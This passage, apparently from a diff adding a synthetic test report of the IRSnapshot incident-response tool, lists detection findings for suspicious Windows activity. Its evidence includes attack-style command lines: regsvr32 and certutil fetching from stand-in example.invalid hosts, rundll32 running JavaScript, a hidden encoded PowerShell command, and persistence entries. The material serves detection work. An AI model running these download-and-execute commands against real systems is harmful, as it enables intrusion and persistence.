+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-000000000582">00000000-0000-0000-0000-000000000582</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058e">00000000-0000-0000-0000-00000000058e</a></div><p class="small">Process IDs: 410, 422<br>Finding ID: <code>d0a3d96b-4c7f-5044-bae5-60629b9f11cb</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.3</span><span class="sev high">high</span><h3>Rundll32 given JavaScript to run<code class="subject">rundll32.exe (PID 441)</code></h3><span class="rule">IRS-P009</span></summary>
+<article id="finding-e012b803-804d-5d47-8c0d-fab8f6cd0013"><h4>Description</h4><p>Rundll32 was started in a form that runs JavaScript through mshtml (RunHTMLApplication). A normal DLL call does not match this rule. IRSnapshot did not interpret or run the script.</p><p>MITRE ATT&amp;CK technique: T1218.011 Rundll32.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Preserve the full command line.</li><li>Check the parent process.</li><li>Review connections and child processes.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Program</dt><dd><code>C:\Windows\System32\rundll32.exe</code></dd><dt>Command line</dt><dd><code>C:\Windows\System32\rundll32.exe &#34;javascript:\&#34;..\mshtml,RunHTMLApplication\&#34;;/* inert synthetic marker */&#34;</code></dd><dt>Script text found</dt><dd><code>javascript:&#34;..\mshtml,RunHTMLApplication&#34;;/* inert synthetic marker */</code></dd></dl>
+<h4>Related records</h4><dl>
+<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-0000000005a1">rundll32.exe (PID 441)</a></dd><dt>Parent processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd>
+</dl><p class="muted small context">Listed for context. These are not additional findings.</p>
+<p class="paper small context">Process IDs: 441. Finding ID: e012b803-804d-5d47-8c0d-fab8f6cd0013. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>command_line</code></td><td data-label="Meaning"><span>Captured argv tokens preserved as evidence; no token was executed.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a1"><code>00000000-0000-0000-0000-0000000005a1</code></a></td></tr><tr><td data-label="Field"><code>executable</code></td><td data-label="Meaning"><span>Captured executable path; it is not a publisher or signature assertion.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a1"><code>00000000-0000-0000-0000-0000000005a1</code></a></td></tr><tr><td data-label="Field"><code>script_pattern</code></td><td data-label="Meaning"><span>The explicit script-oriented pattern occupies argv index 1.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a1"><code>00000000-0000-0000-0000-0000000005a1</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-0000000005a1">00000000-0000-0000-0000-0000000005a1</a></div><p class="small">Process IDs: 441<br>Finding ID: <code>e012b803-804d-5d47-8c0d-fab8f6cd0013</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.4</span><span class="sev high">high</span><h3>Regsvr32 given a remote script<code class="subject">regsvr32.exe (PID 442)</code></h3><span class="rule">IRS-P010</span></summary>
+<article id="finding-732dcb11-4857-5f33-a8d4-367d7b77d400"><h4>Description</h4><p>Regsvr32 was given a remote address (/i:) together with scrobj.dll, a form that can run a remote script. Normal registration of a local component does not match this rule. This does not prove that the script ran.</p><p>MITRE ATT&amp;CK technique: T1218.010 Regsvr32.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Record the remote address without opening it.</li><li>Check the parent process and user.</li><li>Search proxy or DNS logs for it.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Program</dt><dd><code>C:\Windows\System32\regsvr32.exe</code></dd><dt>Command line</dt><dd><code>C:\Windows\System32\regsvr32.exe /s /n /u /i:https://scripts.example.invalid/example.sct scrobj.dll</code></dd><dt>Scriptlet file</dt><dd><code>scrobj.dll</code></dd><dt>Remote option</dt><dd><code>/i:https://scripts.example.invalid/example.sct</code></dd></dl>
+<h4>Related records</h4><dl>
+<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-0000000005a2">regsvr32.exe (PID 442)</a></dd><dt>Parent processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd>
+</dl><p class="muted small context">Listed for context. These are not additional findings.</p>
+<p class="paper small context">Process IDs: 442. Finding ID: 732dcb11-4857-5f33-a8d4-367d7b77d400. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>scriptlet_target</code></td><td data-label="Meaning"><span>A separate target token has the exact Windows basename scrobj.dll.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a2"><code>00000000-0000-0000-0000-0000000005a2</code></a></td></tr><tr><td data-label="Field"><code>command_line</code></td><td data-label="Meaning"><span>Captured argv tokens preserved as evidence; no token was executed.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a2"><code>00000000-0000-0000-0000-0000000005a2</code></a></td></tr><tr><td data-label="Field"><code>executable</code></td><td data-label="Meaning"><span>Captured executable path; it is not a publisher or signature assertion.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a2"><code>00000000-0000-0000-0000-0000000005a2</code></a></td></tr><tr><td data-label="Field"><code>remote_install_argument</code></td><td data-label="Meaning"><span>Inline /i: argument contains a standalone HTTP(S) value.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a2"><code>00000000-0000-0000-0000-0000000005a2</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-0000000005a2">00000000-0000-0000-0000-0000000005a2</a></div><p class="small">Process IDs: 442<br>Finding ID: <code>732dcb11-4857-5f33-a8d4-367d7b77d400</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.5</span><span class="sev high">high</span><h3>Service executable in a user-writable directory<code class="subject">ExampleService</code></h3><span class="rule">IRS-R003</span></summary>
+<article id="finding-087fc8b0-f6eb-5e91-ab72-1f2040a3ac3a"><h4>Description</h4><p>A service is set to run a program from a folder that users can normally write to. Development tools and per-user software do this legitimately. Only the path was checked. This does not show that the folder&#39;s permissions are weak or that the service is malicious.</p><p>MITRE ATT&amp;CK technique: T1543.003 Windows Service.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Identify the product that installed it.</li><li>Check the file&#39;s signature and folder permissions.</li><li>Review the service account and start type.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Name</dt><dd><code>ExampleService</code></dd><dt>Command</dt><dd><code>&#34;C:\Users\ExampleUser\AppData\Local\ExampleVendor\example-service.exe&#34; --synthetic</code></dd><dt>Program in the command</dt><dd><code>C:\Users\ExampleUser\AppData\Local\ExampleVendor\example-service.exe</code></dd><dt>Runs as</dt><dd><code>LocalSystem</code></dd><dt>Startup type</dt><dd><span class="value">automatic</span></dd><dt>Status</dt><dd><span class="value">stopped</span></dd><dt>Why this folder counts</dt><dd><span class="value">The path is inside the Local AppData folder. Only the path was compared, not the folder&#39;s permissions.</span></dd></dl>
+
+<p class="paper small context">Process IDs: none. Finding ID: 087fc8b0-f6eb-5e91-ab72-1f2040a3ac3a. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>username</code></td><td data-label="Meaning"><span>Captured service account name; no SID or privilege is inferred.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000005"><code>00000000-0000-0000-0000-000000000005</code></a></td></tr><tr><td data-label="Field"><code>name</code></td><td data-label="Meaning"><span>Captured service name.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000005"><code>00000000-0000-0000-0000-000000000005</code></a></td></tr><tr><td data-label="Field"><code>startup_type</code></td><td data-label="Meaning"><span>Captured service startup type.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000005"><code>00000000-0000-0000-0000-000000000005</code></a></td></tr><tr><td data-label="Field"><code>status</code></td><td data-label="Meaning"><span>Captured service status; it is not installation-time evidence.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000005"><code>00000000-0000-0000-0000-000000000005</code></a></td></tr><tr><td data-label="Field"><code>path_basis</code></td><td data-label="Meaning"><span>Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000005"><code>00000000-0000-0000-0000-000000000005</code></a></td></tr><tr><td data-label="Field"><code>command</code></td><td data-label="Meaning"><span>Original service command; it was not executed or rewritten.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000005"><code>00000000-0000-0000-0000-000000000005</code></a></td></tr><tr><td data-label="Field"><code>interpreted_target</code></td><td data-label="Meaning"><span>The explicit executable or supported script target retained from evidence.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000005"><code>00000000-0000-0000-0000-000000000005</code></a></td></tr><tr><td data-label="Field"><code>target_provenance</code></td><td data-label="Meaning"><span>The parser records how the target was obtained without executing it.</span><br><code>&#34;raw_command_executable&#34;</code></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000005"><code>00000000-0000-0000-0000-000000000005</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-000000000005">00000000-0000-0000-0000-000000000005</a></div><p class="small">Process IDs: none<br>Finding ID: <code>087fc8b0-f6eb-5e91-ab72-1f2040a3ac3a</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.6</span><span class="sev medium">medium</span><h3>PowerShell encoded command<code class="subject">powershell.exe (PID 420)</code></h3><span class="rule">IRS-P001</span></summary>
+<article id="finding-44f7d2e3-c5b2-5a8b-8c27-d6804ddf5759"><h4>Description</h4><p>PowerShell was given an encoded command, which cannot be read at a glance. Legitimate automation also uses encoded commands, so check what started it and why.</p><p>MITRE ATT&amp;CK technique: T1027.010 Command Obfuscation.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Read the decoded command and note any URLs, files or accounts.</li><li>Check the parent process and user.</li><li>Ask the owner whether a management tool or script runs it.</li></ol>
+
+<h4>Decoded command</h4><p class="small"><strong>Do not paste into PowerShell.</strong> Decoded from the captured command line. Not executed by IRSnapshot. This does not show that it ran, or that it is all that ran. May contain passwords; review before sharing.</p><pre>
+Write-Output &#34;Synthetic fixture only&#34;</pre>
+<h4>Evidence</h4>
+
+<dl><dt>Program</dt><dd><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</code></dd><dt>Command line</dt><dd><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAeQBuAHQAaABlAHQAaQBjACAAZgBpAHgAdAB1AHIAZQAgAG8AbgBsAHkAIgA= -WindowStyle Hidden</code></dd><dt>Option found</dt><dd><code>-EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAeQBuAHQAaABlAHQAaQBjACAAZgBpAHgAdAB1AHIAZQAgAG8AbgBsAHkAIgA=</code></dd></dl>
+<h4>Related records</h4><dl>
+<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a></dd><dt>Parent processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a>, <a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a></dd>
+<dt>Connections</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000003">TCP 127.0.0.1:50000, listening</a></dd></dl><p class="muted small context">Listed for context. These are not additional findings. Connections are matched by process ID, which does not prove who opened them.</p>
+<p class="paper small context">Process IDs: 420. Finding ID: 44f7d2e3-c5b2-5a8b-8c27-d6804ddf5759. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>command_line</code></td><td data-label="Meaning"><span>Captured argv tokens preserved as evidence; no token was executed.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058c"><code>00000000-0000-0000-0000-00000000058c</code></a></td></tr><tr><td data-label="Field"><code>executable</code></td><td data-label="Meaning"><span>Captured executable path; it is not a publisher or signature assertion.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058c"><code>00000000-0000-0000-0000-00000000058c</code></a></td></tr><tr><td data-label="Field"><code>host_option</code></td><td data-label="Meaning"><span>Parsed PowerShell host option &#39;encodedcommand&#39; at argv index 2; its value is shown as captured.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058c"><code>00000000-0000-0000-0000-00000000058c</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-00000000058c">00000000-0000-0000-0000-00000000058c</a></div><p class="small">Process IDs: 420<br>Finding ID: <code>44f7d2e3-c5b2-5a8b-8c27-d6804ddf5759</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.7</span><span class="sev medium">medium</span><h3>Office program started a command shell<code class="subject">WINWORD.EXE started cmd.exe</code></h3><span class="rule">IRS-P004</span></summary>
+<article id="finding-8e8092df-9ef3-5c75-a7bb-83458a7fc9b7"><h4>Description</h4><p>An Office program started a command prompt (cmd.exe), according to the parent process and start times that Windows reported. Legitimate Office automation can do this. Office was recognized by file name only, so this does not verify the publisher or prove an attack.</p><p>MITRE ATT&amp;CK technique: T1059.003 Windows Command Shell.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Ask which document or add-in was in use.</li><li>Read the cmd command line.</li><li>Review what cmd started.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Started by</dt><dd><code>C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</code></dd><dt>Program</dt><dd><code>C:\Windows\System32\cmd.exe</code></dd><dt>Command line</dt><dd><code>C:\Windows\System32\cmd.exe /c echo &#34;Synthetic fixture only&#34;</code></dd><dt>Link</dt><dd><span class="value">direct child of PID 410</span></dd><dt>Parent started</dt><dd><span class="value">2026-09-17 14:00:01 UTC</span></dd><dt>Program started</dt><dd><span class="value">2026-09-17 14:00:03 UTC</span></dd></dl>
+<h4>Related records</h4><dl>
+<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058d">cmd.exe (PID 421)</a></dd><dt>Parent processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Child processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058e">wscript.exe (PID 422)</a></dd>
+</dl><p class="muted small context">Listed for context. These are not additional findings.</p>
+<p class="paper small context">Process IDs: 410, 421. Finding ID: 8e8092df-9ef3-5c75-a7bb-83458a7fc9b7. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>parent.created_at</code></td><td data-label="Meaning"><span>Captured parent creation time required for a temporally consistent tree link.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000582"><code>00000000-0000-0000-0000-000000000582</code></a></td></tr><tr><td data-label="Field"><code>parent.executable</code></td><td data-label="Meaning"><span>Captured parent identity used for case-insensitive basename matching.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000582"><code>00000000-0000-0000-0000-000000000582</code></a></td></tr><tr><td data-label="Field"><code>child.command_line</code></td><td data-label="Meaning"><span>Captured child argv tokens preserved as evidence; no token was executed.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058d"><code>00000000-0000-0000-0000-00000000058d</code></a></td></tr><tr><td data-label="Field"><code>child.created_at</code></td><td data-label="Meaning"><span>Captured child creation time required for a temporally consistent tree link.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058d"><code>00000000-0000-0000-0000-00000000058d</code></a></td></tr><tr><td data-label="Field"><code>child.executable</code></td><td data-label="Meaning"><span>Captured direct-child identity used for basename matching.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058d"><code>00000000-0000-0000-0000-00000000058d</code></a></td></tr><tr><td data-label="Field"><code>relationship</code></td><td data-label="Meaning"><span>The deterministic tree linked both collected records directly.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058d"><code>00000000-0000-0000-0000-00000000058d</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-000000000582">00000000-0000-0000-0000-000000000582</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058d">00000000-0000-0000-0000-00000000058d</a></div><p class="small">Process IDs: 410, 421<br>Finding ID: <code>8e8092df-9ef3-5c75-a7bb-83458a7fc9b7</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.8</span><span class="sev medium">medium</span><h3>Process executable in TEMP<code class="subject">example-installer.exe (PID 430)</code></h3><span class="rule">IRS-P006</span></summary>
+<article id="finding-04cdf928-2109-52cb-83a4-189b3f8a98a3"><h4>Description</h4><p>The program runs from a TEMP folder. Installers and updaters often do this, so the location is a reason to look closer. It does not show whether the program can be trusted.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Check whether an install or update was running.</li><li>Check the file&#39;s signature and creation time.</li><li>Identify what started it.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Program</dt><dd><code>C:\Users\ExampleUser\AppData\Local\Temp\example-installer.exe</code></dd><dt>Why this folder counts</dt><dd><span class="value">The path is inside the TEMP folder. Only the path was compared, not the folder&#39;s permissions.</span></dd></dl>
+<h4>Related records</h4><dl>
+<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000596">example-installer.exe (PID 430)</a></dd><dt>Parent processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd>
+</dl><p class="muted small context">Listed for context. These are not additional findings.</p>
+<p class="paper small context">Process IDs: 430. Finding ID: 04cdf928-2109-52cb-83a4-189b3f8a98a3. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>executable</code></td><td data-label="Meaning"><span>Captured executable path required by this location rule.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000596"><code>00000000-0000-0000-0000-000000000596</code></a></td></tr><tr><td data-label="Field"><code>path_basis</code></td><td data-label="Meaning"><span>Classifier basis; this makes no ACL, trust, or existence claim.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000596"><code>00000000-0000-0000-0000-000000000596</code></a></td></tr><tr><td data-label="Field"><code>normalized_path</code></td><td data-label="Meaning"><span>Lexically normalized Windows path derived only from captured context.</span><br><code>&#34;c:\\users\\exampleuser\\appdata\\local\\temp\\example-installer.exe&#34;</code></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000596"><code>00000000-0000-0000-0000-000000000596</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-000000000596">00000000-0000-0000-0000-000000000596</a></div><p class="small">Process IDs: 430<br>Finding ID: <code>04cdf928-2109-52cb-83a4-189b3f8a98a3</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.9</span><span class="sev medium">medium</span><h3>Certutil used with a download command<code class="subject">certutil.exe (PID 440)</code></h3><span class="rule">IRS-P008</span></summary>
+<article id="finding-88fc97da-e34f-5d70-bf68-7b8c57c26985"><h4>Description</h4><p>Certutil was told to fetch a file from a web address (-urlcache with forced retrieval). Legitimate certificate administration can do this, so review the address and who ran the command.</p><p>MITRE ATT&amp;CK technique: T1105 Ingress Tool Transfer.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Check the source address against approved sites without opening it.</li><li>Locate the output file and record its hash.</li><li>Identify who ran the command.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Program</dt><dd><code>C:\Windows\System32\certutil.exe</code></dd><dt>Command line</dt><dd><code>C:\Windows\System32\certutil.exe -urlcache -split -f https://downloads.example.invalid/sample.txt C:\IRSnapshotFixtures\sample.txt</code></dd><dt>Download options</dt><dd><code>-urlcache -split -f</code></dd><dt>Remote address</dt><dd><code>https://downloads.example.invalid/sample.txt</code></dd></dl>
+<h4>Related records</h4><dl>
+<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-0000000005a0">certutil.exe (PID 440)</a></dd><dt>Parent processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd>
+</dl><p class="muted small context">Listed for context. These are not additional findings.</p>
+<p class="paper small context">Process IDs: 440. Finding ID: 88fc97da-e34f-5d70-bf68-7b8c57c26985. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>command_line</code></td><td data-label="Meaning"><span>Captured argv tokens preserved as evidence; no token was executed.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a0"><code>00000000-0000-0000-0000-0000000005a0</code></a></td></tr><tr><td data-label="Field"><code>executable</code></td><td data-label="Meaning"><span>Captured executable path; it is not a publisher or signature assertion.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a0"><code>00000000-0000-0000-0000-0000000005a0</code></a></td></tr><tr><td data-label="Field"><code>download_options</code></td><td data-label="Meaning"><span>Exact supported certutil option tokens found in captured argv.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a0"><code>00000000-0000-0000-0000-0000000005a0</code></a></td></tr><tr><td data-label="Field"><code>remote_source</code></td><td data-label="Meaning"><span>Standalone HTTP(S) URLCache positional source after supported no-value flags.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-0000000005a0"><code>00000000-0000-0000-0000-0000000005a0</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-0000000005a0">00000000-0000-0000-0000-0000000005a0</a></div><p class="small">Process IDs: 440<br>Finding ID: <code>88fc97da-e34f-5d70-bf68-7b8c57c26985</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.10</span><span class="sev medium">medium</span><h3>Startup entry runs a program from a user folder<code class="subject">ExampleStartup (run key)</code></h3><span class="rule">IRS-R001</span></summary>
+<article id="finding-f176aa58-0223-573f-a24b-2b7b96172e38"><h4>Description</h4><p>A Run key is set to start a program or script from a folder that users can normally write to. Legitimate software that starts at logon uses the same folders. Only the path was checked, not the folder&#39;s permissions.</p><p>MITRE ATT&amp;CK technique: T1547.001 Registry Run Keys / Startup Folder.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Confirm the program with the account owner.</li><li>Check the target&#39;s signature and creation time.</li><li>Check whether it is running now.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Entry</dt><dd><code>ExampleStartup</code></dd><dt>Command</dt><dd><code>&#34;%APPDATA%\ExampleVendor\startup.exe&#34; --synthetic</code></dd><dt>Program in the command</dt><dd><code>%APPDATA%\ExampleVendor\startup.exe</code></dd><dt>Location</dt><dd><code>HKCU\Software\Microsoft\Windows\CurrentVersion\Run</code></dd><dt>Owner SID</dt><dd><code>S-1-5-21-100-200-300-1001</code></dd><dt>Why this folder counts</dt><dd><span class="value">The path is inside the AppData folder. Only the path was compared, not the folder&#39;s permissions.</span></dd></dl>
+
+<p class="paper small context">Process IDs: none. Finding ID: f176aa58-0223-573f-a24b-2b7b96172e38. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>entry_name</code></td><td data-label="Meaning"><span>Captured Run-key value name.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000008"><code>00000000-0000-0000-0000-000000000008</code></a></td></tr><tr><td data-label="Field"><code>owner_sid</code></td><td data-label="Meaning"><span>Captured owner SID used only for owner-scoped environment expansion.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000008"><code>00000000-0000-0000-0000-000000000008</code></a></td></tr><tr><td data-label="Field"><code>location</code></td><td data-label="Meaning"><span>Captured registry location and owner scope.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000008"><code>00000000-0000-0000-0000-000000000008</code></a></td></tr><tr><td data-label="Field"><code>path_basis</code></td><td data-label="Meaning"><span>Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000008"><code>00000000-0000-0000-0000-000000000008</code></a></td></tr><tr><td data-label="Field"><code>command</code></td><td data-label="Meaning"><span>Original Run-key command; it was not executed or rewritten.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000008"><code>00000000-0000-0000-0000-000000000008</code></a></td></tr><tr><td data-label="Field"><code>interpreted_target</code></td><td data-label="Meaning"><span>The explicit executable or supported script target retained from evidence.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000008"><code>00000000-0000-0000-0000-000000000008</code></a></td></tr><tr><td data-label="Field"><code>target_provenance</code></td><td data-label="Meaning"><span>The parser records how the target was obtained without executing it.</span><br><code>&#34;raw_command_executable&#34;</code></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000008"><code>00000000-0000-0000-0000-000000000008</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-000000000008">00000000-0000-0000-0000-000000000008</a></div><p class="small">Process IDs: none<br>Finding ID: <code>f176aa58-0223-573f-a24b-2b7b96172e38</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.11</span><span class="sev medium">medium</span><h3>Scheduled-task target in AppData or TEMP<code class="subject">ExampleTask</code></h3><span class="rule">IRS-R002</span></summary>
+<article id="finding-b11b19bc-012b-59a9-bc56-0c61dc82687b"><h4>Description</h4><p>A scheduled task is set to start a program or script from AppData or TEMP. Legitimate per-user automation uses these folders too. Only the path was checked, not the folder&#39;s permissions.</p><p>MITRE ATT&amp;CK technique: T1053.005 Scheduled Task.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Review the task&#39;s author, triggers and account.</li><li>Inspect the target file.</li><li>Check task history for past runs.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Name</dt><dd><code>ExampleTask</code></dd><dt>Task path</dt><dd><code>\Examples\</code></dd><dt>Runs as</dt><dd><code>ExampleUser</code></dd><dt>State</dt><dd><span class="value">Disabled</span></dd><dt>Enabled</dt><dd><span class="value">No</span></dd><dt>Action 1: Program</dt><dd><code>C:\Users\ExampleUser\AppData\Roaming\ExampleVendor\scheduled.exe</code></dd><dt>Action 1: Program in the command</dt><dd><code>C:\Users\ExampleUser\AppData\Roaming\ExampleVendor\scheduled.exe</code></dd><dt>Action 1: Arguments</dt><dd><code>--synthetic</code></dd><dt>Action 1: Why this folder counts</dt><dd><span class="value">The path is inside the AppData folder. Only the path was compared, not the folder&#39;s permissions.</span></dd><dt>Action 2: Program</dt><dd><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</code></dd><dt>Action 2: Program in the command</dt><dd><code>C:\Users\ExampleUser\AppData\Local\Temp\example script.ps1</code></dd><dt>Action 2: Arguments</dt><dd><code>-NoProfile -File &#34;C:\Users\ExampleUser\AppData\Local\Temp\example script.ps1&#34;</code></dd><dt>Action 2: Why this folder counts</dt><dd><span class="value">The path is inside the TEMP folder. Only the path was compared, not the folder&#39;s permissions.</span></dd></dl>
+
+<p class="paper small context">Process IDs: none. Finding ID: b11b19bc-012b-59a9-bc56-0c61dc82687b. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>enabled</code></td><td data-label="Meaning"><span>Captured enabled state; disabled tasks remain inventory and findings.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>task_path</code></td><td data-label="Meaning"><span>Captured full task namespace path.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>name</code></td><td data-label="Meaning"><span>Captured task name.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>principal</code></td><td data-label="Meaning"><span>Captured task 